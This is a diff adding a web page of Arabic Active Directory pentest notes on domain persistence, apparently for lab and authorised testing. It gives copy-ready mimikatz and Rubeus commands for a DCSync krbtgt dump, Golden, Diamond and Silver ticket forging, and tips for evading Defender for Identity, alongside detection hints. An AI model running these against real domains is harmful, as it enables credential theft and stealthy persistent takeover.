@@ -1,0 +1,605 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Domain Persistence | نوتات AD</title>
+<meta name="description" content="تحافظ على وصولك بعد Domain Admin: التذاكر المزوّرة و DSRM و AdminSDHolder والـ ACL backdoors.">
+<link rel="alternate" hreflang="en" href="en/AD-Domain-Persistence.html">
+<meta property="og:type" content="website">
+<meta property="og:title" content="Domain Persistence | نوتات AD">
+<meta property="og:description" content="تحافظ على وصولك بعد Domain Admin: التذاكر المزوّرة و DSRM و AdminSDHolder والـ ACL backdoors.">
+<meta property="og:url" content="https://f0xk3y.github.io/AD-Notes/AD-Domain-Persistence.html">
+<meta property="og:image" content="https://f0xk3y.github.io/AD-Notes/docs/share.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta name="twitter:card" content="summary_large_image">
+<link rel="icon" href="assets/icon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="assets/site.css">
+<script>try{var t=localStorage.getItem('theme');if(t)document.documentElement.dataset.theme=t}catch(e){}</script>
+</head>
+<body class="note" data-base="" data-ui="{&quot;lang&quot;:&quot;ar&quot;,&quot;copied&quot;:&quot;اتنسخ&quot;,&quot;copyFail&quot;:&quot;انسخ يدوي&quot;,&quot;none&quot;:&quot;مفيش نتايج لـ «{q}». جرّب كلمة أقصر أو الاسم الإنجليزي.&quot;,&quot;other&quot;:&quot;دوّر في النسخة الإنجليزي&quot;,&quot;count&quot;:&quot;{n} نتيجة&quot;,&quot;first&quot;:&quot;أول {m} من {n} نتيجة&quot;,&quot;fail&quot;:&quot;ملف البحث متحمّلش. اتأكد إن فولدر assets جنب الصفحة.&quot;}">
+<svg class="sprite" aria-hidden="true"><symbol id="i-git" viewBox="0 0 16 16"><path fill="currentColor" d="M8 0a8 8 0 0 0-2.53 15.59c.4.07.55-.17.55-.38l-.01-1.49c-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82a7.6 7.6 0 0 1 4 0c1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48l-.01 2.2c0 .21.15.46.55.38A8 8 0 0 0 8 0Z"/></symbol>
+<symbol id="i-search" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M13.5 13.5 18 18M8.5 15a6.5 6.5 0 1 0 0-13 6.5 6.5 0 0 0 0 13Z"/></symbol>
+<symbol id="i-menu" viewBox="0 0 20 20"><path fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" d="M2 5h16M2 10h16M2 15h16"/></symbol>
+<symbol id="i-theme" viewBox="0 0 20 20"><circle cx="10" cy="10" r="7" fill="none" stroke="currentColor" stroke-width="2"/><path fill="currentColor" d="M10 3a7 7 0 0 1 0 14Z"/></symbol></svg>
+<a class="skip" href="#main">روح للمحتوى</a>
+<header class="bar">
+<button type="button" class="ib menu" aria-expanded="false" aria-controls="nav"><svg aria-hidden="true"><use href="#i-menu"/></svg><span>المحتويات</span></button>
+<a class="brand" href="index.html">نوتات AD</a>
+<button type="button" class="ib find" aria-haspopup="dialog"><svg aria-hidden="true"><use href="#i-search"/></svg><span>ابحث في النوتات</span><kbd>/</kbd></button>
+<button type="button" class="ib theme" aria-label="غيّر الوضع الفاتح أو الغامق" title="غيّر الوضع الفاتح أو الغامق"><svg aria-hidden="true"><use href="#i-theme"/></svg></button>
+<a class="lang" href="en/AD-Domain-Persistence.html" lang="en" hreflang="en">English</a>
+</header>
+<div class="layout">
+<nav id="nav" aria-label="النوتات والأقسام"><ol class="path"><li class="band b1"><span class="held">معاك يوزر عادي</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li><a class="stop" href="Windows-Local-PrivEsc.html" dir="ltr">Windows Local PrivEsc</a></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">إنت أدمن على جهاز</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">إنت Domain Admin</span><ol><li class="cur"><a class="stop" href="AD-Domain-Persistence.html" aria-current="page" dir="ltr">Domain Persistence</a><ol class="toc"><li><a href="#AD-Domain-Persistence-s2">0. فكرة الـ Persistence و&quot;الذهب&quot;</a><ol><li><a href="#AD-Domain-Persistence-s3">مقارنة قوة الـ Persistence</a></li></ol></li><li><a href="#AD-Domain-Persistence-s4">1. Golden Ticket</a><ol><li><a href="#AD-Domain-Persistence-s5">الفكرة</a></li><li><a href="#AD-Domain-Persistence-s6">المتطلبات</a></li><li><a href="#AD-Domain-Persistence-s7">mimikatz</a></li><li><a href="#AD-Domain-Persistence-s8">Rubeus</a></li><li><a href="#AD-Domain-Persistence-s9">من غير ملفات (via loader / BetterSafetyKatz)</a></li></ol></li><li><a href="#AD-Domain-Persistence-s10">2. Diamond Ticket</a><ol><li><a href="#AD-Domain-Persistence-s11">الفكرة</a></li><li><a href="#AD-Domain-Persistence-s12">المتطلبات</a></li><li><a href="#AD-Domain-Persistence-s13">Rubeus</a></li></ol></li><li><a href="#AD-Domain-Persistence-s14">3. Silver Ticket</a><ol><li><a href="#AD-Domain-Persistence-s15">الفكرة</a></li><li><a href="#AD-Domain-Persistence-s16">المتطلبات</a></li><li><a href="#AD-Domain-Persistence-s17">Rubeus</a></li><li><a href="#AD-Domain-Persistence-s18">mimikatz</a></li></ol></li><li><a href="#AD-Domain-Persistence-s19">4. DSRM (Directory Services Restore Mode)</a><ol><li><a href="#AD-Domain-Persistence-s20">الفكرة</a></li><li><a href="#AD-Domain-Persistence-s21">خطوات الاستغلال</a></li></ol></li><li><a href="#AD-Domain-Persistence-s25">5. Custom SSP (Security Support Provider)</a><ol><li><a href="#AD-Domain-Persistence-s26">الفكرة</a></li><li><a href="#AD-Domain-Persistence-s27">الطريقة 1: Drop DLL + Registry</a></li><li><a href="#AD-Domain-Persistence-s28">الطريقة 2: Inject في LSASS (في الذاكرة)</a></li></ol></li><li><a href="#AD-Domain-Persistence-s29">6. Skeleton Key</a><ol><li><a href="#AD-Domain-Persistence-s30">الفكرة</a></li></ol></li><li><a href="#AD-Domain-Persistence-s31">7. DCShadow</a><ol><li><a href="#AD-Domain-Persistence-s32">الفكرة</a></li></ol></li><li><a href="#AD-Domain-Persistence-s33">8. SID History</a><ol><li><a href="#AD-Domain-Persistence-s34">الفكرة</a></li></ol></li><li><a href="#AD-Domain-Persistence-s35">9. AdminSDHolder</a><ol><li><a href="#AD-Domain-Persistence-s36">الفكرة</a></li><li><a href="#AD-Domain-Persistence-s37">الاستغلال (كـ Domain Admin)</a></li></ol></li><li><a href="#AD-Domain-Persistence-s43">10. ACL Backdoors على الـ Domain Root (DCSync Persistence)</a><ol><li><a href="#AD-Domain-Persistence-s44">الفكرة</a></li><li><a href="#AD-Domain-Persistence-s45">إضافة صلاحيات DCSync</a></li><li><a href="#AD-Domain-Persistence-s46">اتأكد وشغّل DCSync</a></li></ol></li><li><a href="#AD-Domain-Persistence-s47">11. Shadow Credentials (msDS-KeyCredentialLink)</a><ol><li><a href="#AD-Domain-Persistence-s48">الفكرة</a></li></ol></li><li><a href="#AD-Domain-Persistence-s49">12. Golden Certificate (ADCS)</a><ol><li><a href="#AD-Domain-Persistence-s50">الفكرة</a></li></ol></li><li><a href="#AD-Domain-Persistence-s51">13. Golden gMSA</a><ol><li><a href="#AD-Domain-Persistence-s52">الفكرة</a></li></ol></li><li><a href="#AD-Domain-Persistence-s53">14. Security Descriptors (WMI / WinRM / Registry Backdoors)</a><ol><li><a href="#AD-Domain-Persistence-s54">الفكرة</a></li></ol></li><li><a href="#AD-Domain-Persistence-s60">15. Domain DPAPI Backup Key</a><ol><li><a href="#AD-Domain-Persistence-s61">الفكرة</a></li><li><a href="#AD-Domain-Persistence-s62">الاستخراج والاستخدام</a></li></ol></li><li><a href="#AD-Domain-Persistence-s63">الدفاع والتعافي (Defense &amp; Recovery)</a></li><li><a href="#AD-Domain-Persistence-s64">المراجع</a></li></ol></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">في أي مرحلة</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<main id="main" tabindex="-1"><article class="prose">
+<h1 id="AD-Domain-Persistence-s1">Active Directory – Domain Persistence</h1>
+<p class="need b3"><span>محتاج تبدأ وإنت:</span> إنت Domain Admin</p>
+
+<blockquote>
+<p class="k k-intro">نوتة تقنيات الـ Persistence في Active Directory‏:‏ إزاي تحافظ على سيطرتك على الدومين <strong>بعد</strong> ما توصل Domain Admin / DA‏.‏ كل تقنية معاها شرح بالعربي‏،‏ الأوامر‏،‏ الأدوات (بادج GitHub)‏،‏ ومدة بقائها والكشف عنها‏.‏</p>
+<p class="k k-warn">كل التقنيات دي بتفترض إنك <strong>already معاك صلاحيات عالية</strong> (Domain Admin أو وصول للـ DC)‏.‏ دي persistence مش privilege escalation‏.‏</p>
+<p class="k k-warn">للاستخدام في اللابات والاختبارات المصرّح بيها فقط‏.‏</p>
+</blockquote>
+<h2 id="AD-Domain-Persistence-s2"><span class="num">0‏.‏</span> فكرة الـ Persistence و&quot;الذهب&quot; <a class="anchor" href="#AD-Domain-Persistence-s2" aria-label="لينك القسم ده">#</a></h2>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart TD
+    DA[Domain Admin / وصول للـ DC] --&gt; SECRET{أنهي سر تسرقه؟}
+    SECRET --&gt;|krbtgt hash/AES| GT[Golden Ticket&lt;br/&gt;تزوّر أي TGT]
+    SECRET --&gt;|service/computer hash| ST[Silver Ticket&lt;br/&gt;تزوّر TGS لخدمة]
+    SECRET --&gt;|CA private key| GC[Golden Certificate&lt;br/&gt;تزوّر شهادات]
+    SECRET --&gt;|KDS root key| GG[Golden gMSA&lt;br/&gt;تحسب باسوردات gMSA]
+    SECRET --&gt;|DSRM hash| DSRM[DSRM Admin&lt;br/&gt;PTH للـ DC]
+    DA --&gt; ACL[ACL Backdoors&lt;br/&gt;AdminSDHolder / DCSync]
+    DA --&gt; KEY[msDS-KeyCredentialLink&lt;br/&gt;Shadow Credentials]
+    DA --&gt; LSASS[Skeleton Key / SSP&lt;br/&gt;في ذاكرة الـ DC]</pre></figure>
+<p class="k k-note"><strong>الفكرة الأساسية‏:‏</strong> كل تقنيات الـ Golden/Silver/Certificate/gMSA بتعتمد على سرقة <strong>سر طويل العمر</strong> (long-term secret) من الدومين‏.‏ السر ده بيفضل صالح لحد ما <strong>يتغيّر</strong>‏،‏ وأغلب الأسرار دي نادرًا ما بتتغيّر (<code>krbtgt</code>‏،‏ الـ CA key‏،‏ الـ KDS root key‏،‏ DSRM) — عشان كده الـ persistence بتفضل شغالة شهور وسنين‏.‏</p>
+<h3 id="AD-Domain-Persistence-s3">مقارنة قوة الـ Persistence <a class="anchor" href="#AD-Domain-Persistence-s3" aria-label="لينك القسم ده">#</a></h3>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>التقنية</th>
+<th>السر المطلوب</th>
+<th>مدة البقاء</th>
+<th>الكشف</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>DPAPI Domain Backup Key</strong></td>
+<td>الـ backup key</td>
+<td>☠️ لا بتتغيّر أبدًا عمليًا</td>
+<td>صعب جدًا</td>
+</tr>
+<tr>
+<td><strong>Golden gMSA</strong></td>
+<td>KDS root key</td>
+<td>☠️ مفيش طريقة معروفة لتدويره</td>
+<td>صعب</td>
+</tr>
+<tr>
+<td><strong>Golden Certificate</strong></td>
+<td>CA private key</td>
+<td>🔥🔥🔥🔥🔥 (لحد ما الـ CA يتجدد‏،‏ سنين)</td>
+<td>متوسط (ADCS logs)</td>
+</tr>
+<tr>
+<td><strong>DSRM</strong></td>
+<td>DSRM hash</td>
+<td>🔥🔥🔥🔥🔥 (نادرًا بيتغيّر)</td>
+<td>registry key alert</td>
+</tr>
+<tr>
+<td><strong>Golden Ticket</strong></td>
+<td>krbtgt hash/AES</td>
+<td>🔥🔥🔥🔥 (لحد ما krbtgt يتغيّر <strong>مرتين</strong>)</td>
+<td>متوسط (Kerberos anomalies)</td>
+</tr>
+<tr>
+<td><strong>AdminSDHolder / ACL</strong></td>
+<td>— (تعديل دائم)</td>
+<td>🔥🔥🔥🔥 (لحد ما يتصلح يدوي)</td>
+<td>ACL monitoring</td>
+</tr>
+<tr>
+<td><strong>Shadow Credentials</strong></td>
+<td>Write على الهدف</td>
+<td>🔥🔥🔥 (لحد ما المفتاح يتشال)</td>
+<td>KeyCredentialLink audit</td>
+</tr>
+<tr>
+<td><strong>Silver Ticket</strong></td>
+<td>service/machine hash</td>
+<td>🔥🔥 (لحد ما باسورد الخدمة يتغيّر)</td>
+<td>صعب (مفيش DC traffic)</td>
+</tr>
+<tr>
+<td><strong>Skeleton Key</strong></td>
+<td>— (في LSASS)</td>
+<td>🔥 (بيختفي مع reboot الـ DC)</td>
+<td>LSASS / patch alert</td>
+</tr>
+</tbody></table></div>
+<h2 id="AD-Domain-Persistence-s4"><span class="num">1‏.‏</span> Golden Ticket <a class="anchor" href="#AD-Domain-Persistence-s4" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/gentilkiwi/mimikatz"><svg aria-hidden="true"><use href="#i-git"/></svg>gentilkiwi/mimikatz</a>
+<a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a></p>
+<h3 id="AD-Domain-Persistence-s5">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s5" aria-label="لينك القسم ده">#</a></h3>
+<p>الـ <strong>Golden Ticket</strong> هو <strong>TGT مزوّر</strong> (Ticket-Granting Ticket)‏.‏ الـ TGT بيتشفّر ويتوقّع بمفتاح حساب <strong><code>krbtgt</code></strong>‏.‏ طول ما إنت معاك الـ hash بتاع <code>krbtgt</code>‏،‏ تقدر تعمل TGT <strong>من الصفر</strong> لأي يوزر (حتى يوزر مش موجود)‏،‏ بأي صلاحيات‏،‏ وتدخل بيه على أي خدمة في الدومين‏.‏ الـ DC بيثق في أي TGT متشفّر صح بمفتاح <code>krbtgt</code> من غير ما يسأل‏.‏</p>
+<h3 id="AD-Domain-Persistence-s6">المتطلبات <a class="anchor" href="#AD-Domain-Persistence-s6" aria-label="لينك القسم ده">#</a></h3>
+<ul>
+<li><strong>اسم الدومين‏:‏</strong> <code>(Get-ADDomain).DNSRoot</code></li>
+<li><strong>Domain SID‏:‏</strong> <code>(Get-ADDomain).DomainSID.Value</code></li>
+<li><strong>hash بتاع <code>krbtgt</code></strong> (NTLM/RC4 أو AES) — بتجيبه بـ DCSync أو من الـ DC‏.‏</li>
+<li><strong>اليوزر اللي هتنتحله</strong> (غالبًا Administrator)‏.‏</li>
+</ul>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">جيب hash الـ krbtgt بـ DCSync</bdi></span>
+Invoke-Mimikatz -Command '&quot;lsadump::dcsync /user:&lt;domain&gt;\krbtgt&quot;'</code></pre></div>
+<h3 id="AD-Domain-Persistence-s7">mimikatz <a class="anchor" href="#AD-Domain-Persistence-s7" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>kerberos::golden /user:Administrator /domain:dollarcorp.moneycorp.local /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /krbtgt:&lt;NTLM_HASH&gt; /ptt
+
+<span class="c"># <bdi dir="rtl">بتحكم كامل في خصائص التذكرة</bdi></span>
+kerberos::golden /user:Administrator /domain:wargrey.mon /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /krbtgt:&lt;NTLM_HASH&gt; /id:500 /groups:512 /startoffset:0 /endin:600 /renewmax:10080 /ptt</code></pre></div>
+<p class="k k-note"><strong>شرح الـ options‏:‏</strong></p>
+<ul>
+<li><code>/user</code>‏:‏ اسم اليوزر اللي التذكرة هتتعمل باسمه‏.‏</li>
+<li><code>/sid</code>‏:‏ الـ Domain SID‏.‏</li>
+<li><code>/krbtgt</code>‏:‏ الـ RC4 (NTLM) hash بتاع krbtgt‏.‏ (أو <code>/aes256</code> للمفتاح الأقوى)‏.‏</li>
+<li><code>/id:500</code>‏:‏ الـ RID (500 = Administrator)‏.‏</li>
+<li><code>/groups:512</code>‏:‏ الـ RIDs بتاعة الجروبات (512 = Domain Admins)‏.‏</li>
+<li><code>/startoffset:0 /endin:600 /renewmax:10080</code>‏:‏ التذكرة تبدأ دلوقتي‏،‏ صالحة 600 دقيقة‏،‏ تتجدد لـ 7 أيام‏.‏</li>
+<li><code>/ptt</code>‏:‏ <strong>Pass-The-Ticket</strong> — يحقن التذكرة في الـ session الحالية على طول‏.‏</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> الافتراضي بيعمل تذاكر بعمر <strong>10 سنين</strong> = راية حمراء واضحة‏.‏ <strong>خلي العمر طبيعي</strong> (<code>/endin:600 /renewmax:10080</code>)‏.‏ استخدم <strong>AES256</strong> (<code>/aes256</code>) بدل RC4 عشان ماتعملش &quot;encryption downgrade&quot; اللي MDI بيكشفه‏.‏ غيّر الـ <code>/startoffset</code> ماينفعش‏.‏</p>
+<h3 id="AD-Domain-Persistence-s8">Rubeus <a class="anchor" href="#AD-Domain-Persistence-s8" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Rubeus.exe golden /aes256:&lt;AES256_KEY&gt; /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /user:Administrator /ldap /printcmd</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>/ldap</code> بيخلي Rubeus يسأل الـ DC عن القيم الحقيقية (flags‏،‏ groups‏،‏ pgid‏،‏ netbios) بتاعة اليوزر عشان التذكرة تبقى <strong>شبه الحقيقية بالظبط</strong> — أكثر شبهًا بالواقع (أهدى)‏.‏ بيبعت 3 استعلامات LDAP‏:‏</p>
+<ol>
+<li>flags بتاعة اليوزر في <code>/user</code>‏.‏</li>
+<li><code>/groups</code> و <code>/pgid</code> و <code>/minpassage</code> و <code>/maxpassage</code>‏.‏</li>
+<li>الـ netbios بتاع الدومين الحالي‏.‏</li>
+</ol>
+<p class="k k-warn">لو جمعت القيم دي قبل كده‏،‏ حطها يدوي في الأمر بدل <code>/ldap</code> (أهدى شوية — استعلامات LDAP أقل)‏.‏ <code>/printcmd</code> بيطبع الأمر الجاهز من غير ما يعمل التذكرة‏.‏</p>
+<h3 id="AD-Domain-Persistence-s9">من غير ملفات (via loader / BetterSafetyKatz) <a class="anchor" href="#AD-Domain-Persistence-s9" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>BetterSafetyKatz.exe &quot;kerberos::golden /User:Administrator /domain:us.techcorp.local /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /krbtgt:&lt;NTLM_HASH&gt; /startoffset:0 /endin:600 /renewmax:10080 /ptt&quot; &quot;exit&quot;</code></pre></div>
+<p class="k k-opsec"><strong>الكشف‏:‏</strong> TGT بعمر غريب‏،‏ encryption downgrade لـ RC4‏،‏ أو تذكرة ليوزر مش موجود — كلها MDI بيكشفها‏.‏ الـ <strong>Event 4769</strong> (TGS request) من غير <strong>4768</strong> (TGT request) مقابل ليه = مؤشر Golden Ticket‏.‏</p>
+<h2 id="AD-Domain-Persistence-s10"><span class="num">2‏.‏</span> Diamond Ticket <a class="anchor" href="#AD-Domain-Persistence-s10" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a></p>
+<h3 id="AD-Domain-Persistence-s11">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s11" aria-label="لينك القسم ده">#</a></h3>
+<p>الفرق عن الـ Golden‏:‏</p>
+<ul>
+<li><strong>Golden Ticket</strong> = <strong>تزوير</strong> TGT من الصفر (مفيش طلب TGT حقيقي اتبعت للـ DC أصلًا)‏.‏</li>
+<li><strong>Diamond Ticket</strong> = <strong>تعديل</strong> TGT حقيقي‏:‏ بتطلب TGT عادي من الـ DC‏،‏ بتفكّه بمفتاح <code>krbtgt</code> (AES)‏،‏ بتعدّل محتواه (الجروبات‏،‏ اليوزر)‏،‏ وتعيد تشفيره‏.‏</li>
+</ul>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart LR
+    REQ[تطلب TGT حقيقي من الـ DC] --&gt; DEC[تفكّه بمفتاح krbtgt AES]
+    DEC --&gt; MOD[تعدّل PAC&lt;br/&gt;جروبات / يوزر]
+    MOD --&gt; ENC[تعيد تشفيره بمفتاح krbtgt]
+    ENC --&gt; USE[TGT شبه حقيقي 100%]</pre></figure>
+<p class="k k-note"><strong>ليه أهدى (OPSEC)؟</strong></p>
+<ul>
+<li><strong>أوقات التذكرة حقيقية</strong> لأنها TGT أصلي صادر من الـ DC (مش قيم مزوّرة ممكن تبان غلط)‏.‏</li>
+<li>فيه <strong>طلب TGT حقيقي (4768)</strong> مقابل لطلبات الـ TGS‏،‏ فمفيش &quot;TGS من غير TGT&quot; اللي بيكشف الـ Golden‏.‏</li>
+</ul>
+<h3 id="AD-Domain-Persistence-s12">المتطلبات <a class="anchor" href="#AD-Domain-Persistence-s12" aria-label="لينك القسم ده">#</a></h3>
+<ul>
+<li><strong>AES 256/128 key</strong> بتاع <code>krbtgt</code> (أو RC4/AES بتاع اليوزر نفسه)‏.‏</li>
+<li>يوزر للانتحال‏،‏ اسم الدومين‏،‏ اسم الـ DC‏.‏</li>
+</ul>
+<h3 id="AD-Domain-Persistence-s13">Rubeus <a class="anchor" href="#AD-Domain-Persistence-s13" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">بـ credentials يوزر عادي</bdi></span>
+Rubeus.exe diamond /krbkey:&lt;AES256_KEY&gt; /user:studentx /password:StudentxPassword /enctype:aes /ticketuser:administrator /ticketuserid:500 /groups:512 /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt
+
+<span class="c"># <bdi dir="rtl">باستخدام /tgtdeleg بدل الـ credentials (لو معاك session كيوزر دومين)</bdi></span>
+Rubeus.exe diamond /krbkey:&lt;AES256_KEY&gt; /tgtdeleg /enctype:aes /ticketuser:administrator /ticketuserid:500 /groups:512 /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /createnetonly:C:\Windows\System32\cmd.exe /show /ptt</code></pre></div>
+<p class="k k-note"><strong>شرح الـ options‏:‏</strong></p>
+<ul>
+<li><code>/krbkey</code>‏:‏ مفتاح AES بتاع <code>krbtgt</code>‏.‏</li>
+<li><code>/user</code> + <code>/password</code>‏:‏ حساب حقيقي بيطلب بيه الـ TGT الأصلي‏.‏</li>
+<li><code>/tgtdeleg</code>‏:‏ بديل للـ credentials — بياخد TGT للـ session الحالية بخدعة الـ delegation‏.‏</li>
+<li><code>/ticketuser</code> + <code>/ticketuserid</code>‏:‏ اليوزر اللي هتنتحله في التذكرة المعدّلة‏.‏</li>
+<li><code>/createnetonly</code>‏:‏ بيعمل process مخفي (<code>logon type 9</code>) يحط التذكرة فيه من غير ما يأثر على الـ session بتاعتك‏.‏</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> أهدى من Golden Ticket بوضوح‏.‏ لسه محتاج مفتاح <code>krbtgt</code>‏.‏</p>
+<p class="k k-note"><strong>ليه أهدى؟ (ملخّص الكورس)‏:‏</strong></p>
+<ul>
+<li>Golden = <strong>تزوير</strong> TGT‏،‏ Diamond = <strong>تعديل</strong> TGT حقيقي ‏←‏ أوقات التذكرة (start / end / renew) <strong>حقيقية</strong> لأن الـ DC هو اللي أصدرها‏.‏</li>
+<li>في الـ Golden مفيش <strong>AS-REQ</strong> (طلب TGT) مقابل طلبات الـ TGS لأن التذكرة اتزوّرت offline — ده بالظبط اللي بيتكشف‏.‏ في الـ Diamond فيه طلب TGT حقيقي في الـ logs‏.‏</li>
+</ul>
+<h2 id="AD-Domain-Persistence-s14"><span class="num">3‏.‏</span> Silver Ticket <a class="anchor" href="#AD-Domain-Persistence-s14" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/Rubeus"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/Rubeus</a></p>
+<h3 id="AD-Domain-Persistence-s15">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s15" aria-label="لينك القسم ده">#</a></h3>
+<p>الـ <strong>Silver Ticket</strong> هو <strong>TGS مزوّر</strong> (Service Ticket) لخدمة معيّنة على سيرفر معيّن‏.‏ بيتشفّر بـ hash بتاع <strong>حساب الخدمة</strong> (أو حساب الجهاز) مش <code>krbtgt</code>‏.‏ يعني مداه <strong>محدود بخدمة واحدة على سيرفر واحد</strong>‏،‏ بس ميزته إنه <strong>مش بيكلّم الـ DC خالص</strong> (التذكرة بتتقدّم للخدمة مباشرةً) ‏←‏ صعب جدًا في الكشف‏.‏</p>
+<div class="table" tabindex="0"><table><thead><tr>
+<th></th>
+<th>Golden</th>
+<th>Silver</th>
+</tr>
+</thead><tbody><tr>
+<td>النوع</td>
+<td>TGT مزوّر</td>
+<td>TGS مزوّر</td>
+</tr>
+<tr>
+<td>المفتاح</td>
+<td><code>krbtgt</code></td>
+<td>حساب الخدمة / الجهاز</td>
+</tr>
+<tr>
+<td>المدى</td>
+<td>كل الدومين</td>
+<td>خدمة واحدة على سيرفر واحد</td>
+</tr>
+<tr>
+<td>بيكلّم الـ DC؟</td>
+<td>أيوه</td>
+<td>❌ لأ (أهدى)</td>
+</tr>
+</tbody></table></div>
+<h3 id="AD-Domain-Persistence-s16">المتطلبات <a class="anchor" href="#AD-Domain-Persistence-s16" aria-label="لينك القسم ده">#</a></h3>
+<ul>
+<li><strong>hash حساب الخدمة</strong> (أو <strong>NTLM hash بتاع الجهاز</strong> لو الخدمة شغالة كـ machine account)‏.‏</li>
+<li><strong>Domain SID</strong>‏.‏</li>
+<li><strong>SPN</strong> الخدمة (أو hostname الجهاز)‏.‏</li>
+<li>اليوزر اللي هتنتحله‏.‏</li>
+</ul>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">جيب NTLM hash بتاع الجهاز</bdi></span>
+Invoke-Mimikatz -Command '&quot;lsadump::lsa /patch&quot;'</code></pre></div>
+<h3 id="AD-Domain-Persistence-s17">Rubeus <a class="anchor" href="#AD-Domain-Persistence-s17" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Rubeus.exe silver /service:MSSQLSvc/pdc.wargrey.mon:1433 /rc4:&lt;NTLM_HASH&gt; /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /user:Administrator /domain:wargrey.mon /ptt
+
+Rubeus.exe silver /service:http/dcorp-dc.dollarcorp.moneycorp.local /rc4:&lt;NTLM_HASH&gt; /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /user:Administrator /domain:dollarcorp.moneycorp.local /ldap /ptt</code></pre></div>
+<h3 id="AD-Domain-Persistence-s18">mimikatz <a class="anchor" href="#AD-Domain-Persistence-s18" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>kerberos::golden /user:Administrator /rc4:&lt;NTLM_HASH&gt; /sid:S-1-5-21-&lt;DOMAIN_SID&gt; /target:dcorp-dc.dollarcorp.moneycorp.local /domain:dollarcorp.moneycorp.local /service:HOST /ptt</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> في mimikatz بتستخدم نفس أمر <code>kerberos::golden</code> بس بتضيف <code>/target</code> (السيرفر) و <code>/service</code> (نوع الخدمة) و <code>/rc4</code> (hash الجهاز/الخدمة) — فيطلّع silver بدل golden‏.‏</p>
+<p class="k k-note"><strong>أنهي خدمة تستهدف؟</strong> حسب اللي عايز تعمله‏:‏</p>
+<ul>
+<li><code>CIFS</code> ‏→‏ وصول للملفات والـ shares‏.‏</li>
+<li><code>HOST</code> ‏→‏ تشغيل أوامر / scheduled tasks‏.‏</li>
+<li><code>HOST</code> + <code>RPCSS</code> ‏→‏ WMI‏.‏</li>
